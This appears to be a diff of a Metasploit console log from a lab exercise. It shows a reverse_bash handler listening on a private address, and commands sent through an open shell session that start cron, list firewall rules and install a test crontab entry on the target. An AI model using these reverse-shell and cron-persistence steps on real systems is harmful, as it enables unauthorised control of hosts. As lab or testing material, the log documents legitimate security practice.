@@ -24,12 +24,12 @@ Jobs
   --  ----                    -------                ------------
   1   Exploit: multi/handler  cmd/unix/reverse_bash  tcp://192.168.175.131:4445
 
-resource (/tmp/p4.rc)> echo === 4.5 cron running and no firewall in the way, on the target ===
-[*] exec: echo === 4.5 cron running and no firewall in the way, on the target ===
+resource (/tmp/p4.rc)> echo === 4.5 cron state and firewall on the target ===
+[*] exec: echo === 4.5 cron state and firewall on the target ===
 
-=== 4.5 cron running and no firewall in the way, on the target ===
-resource (/tmp/p4.rc)> sessions -i 2 -c "/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null"
-[*] Running '/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null' on shell session 2 (192.168.175.135)
+=== 4.5 cron state and firewall on the target ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "date -u; /etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -2; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---spool; ls -ld /var/spool/cron/crontabs; echo ---testjob; echo '* * * * * /bin/echo CRON_RAN >> /tmp/cron-test.txt' | crontab -; crontab -l; ls -l /var/spool/cron/crontabs/"
+[*] Running 'date -u; /etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -2; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---spool; ls -ld /var/spool/cron/crontabs; echo ---testjob; echo '* * * * * /bin/echo CRON_RAN >> /tmp/cron-test.txt' | crontab -; crontab -l; ls -l /var/spool/cron/crontabs/' on shell session 2 (192.168.175.135)
+Sat Dec 26 14:26:03 UTC 2026
  * Starting periodic command scheduler crond
    ...fail!
-root      4514  0.0  0.0   2104   896 ?        Ss   04:38   0:00 /usr/sbin/cron
